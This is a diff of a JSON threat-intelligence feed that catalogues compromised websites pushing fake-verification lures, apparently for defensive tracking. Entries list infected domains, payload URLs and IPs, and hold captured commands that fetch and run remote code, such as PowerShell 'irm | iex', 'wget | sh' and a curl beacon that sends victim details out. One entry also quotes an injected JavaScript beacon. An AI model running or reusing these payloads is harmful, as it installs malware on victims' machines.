@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "espaciobienesraicescuu.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/nMP04VDTKBsFu-7r=333c1f1e24381303"
+    ],
+    "IP": [
+      "159.198.67.139"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/nMP04VDTKBsFu-7r=333c1f1e24381303"
+    ],
+    "ReportId": "cmx6bdjf70bi80omldzeyy6yo",
+    "ScannedAt": "2026-12-02T16:02:11.534000+00:00"
+  },
+  {
     "UrlDomain": "alexiayourpalmbeachrealtor.com",
     "DeliveryUrl": [
       "hotelcapodistella-elba.com"
@@ -7293,144 +7312,5 @@
     ],
     "ReportId": "cmx22x2pu029j0omly614rv42",
     "ScannedAt": "2026-11-29T16:54:21.772000+00:00"
-  },
-  {
-    "UrlDomain": "rajasulphur.com",
-    "DeliveryUrl": [
-      "codes-veri.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "103.86.176.105"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=8ea5ff56-2776-4552-a51d-e66caacd12fe&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frajasulphur[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T16%3A32%3A44.926Z&lastShellAt=2026-11-29T16%3A32%3A44.926Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmx22708q01ic0oml5ab8ybod",
-    "ScannedAt": "2026-11-29T16:34:05.506000+00:00"
-  },
-  {
-    "UrlDomain": "www.anilnutrients.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "162.215.118.34"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx225cjk01hf0oml69os0ocy",
-    "ScannedAt": "2026-11-29T16:32:47.800000+00:00"
-  },
-  {
-    "UrlDomain": "gon3d.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://platform.twitter.com/jot.html"
-    ],
-    "IP": [
-      "82.98.171.28"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/a8d22902bb508db1",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=46ce550b5f1e14a4a0e04918d929c3cc85b3683eb82f776e&amp;_v=29932831",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/a8d22902bb508db1'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/a8d22902bb508db1"
-    ],
-    "ReportId": "cmx224fuk01fz0omlev0archr",
-    "ScannedAt": "2026-11-29T16:32:05.756000+00:00"
-  },
-  {
-    "UrlDomain": "sapin.cz",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "46.234.108.26"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/df149e6bab0d0467",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29932830",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29932830",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/df149e6bab0d0467'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/df149e6bab0d0467"
-    ],
-    "ReportId": "cmx2230tk01dd0omlixmbjlum",
-    "ScannedAt": "2026-11-29T16:30:59.634000+00:00"
-  },
-  {
-    "UrlDomain": "www.islipcountrydeli.com",
-    "DeliveryUrl": [
-      "vendor-application.com",
-      "delivery-js-static.com",
-      "document.head.appendchild"
-    ],
-    "PayloadUrl": [
-      "https://vendor-application.com/MJnBK",
-      "https://delivery-js-static.com"
-    ],
-    "IP": [
-      "45.40.146.94"
-    ],
-    "Related": [
-      {
-        "Value": "https://delivery-js-static.com/e.js?_=1795969036838",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=visit&amp;note=&amp;page=https%3a%2f%2fwww.islipcountrydeli.com%2f&amp;ref=&amp;_=1795969038927",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=click&amp;note=&amp;page=https%3a%2f%2fwww.islipcountrydeli.com%2f&amp;ref=&amp;_=1795969040535",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/MJnBK';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "ResolvedDownloadUrl": [
-      "https://vendor-application.com/MJnBK",
-      "https://delivery-js-static.com"
-    ],
-    "ReportId": "cmx21lsla00v20oml76kn6yk8",
-    "ScannedAt": "2026-11-29T16:17:35.813000+00:00"
   }
 ]
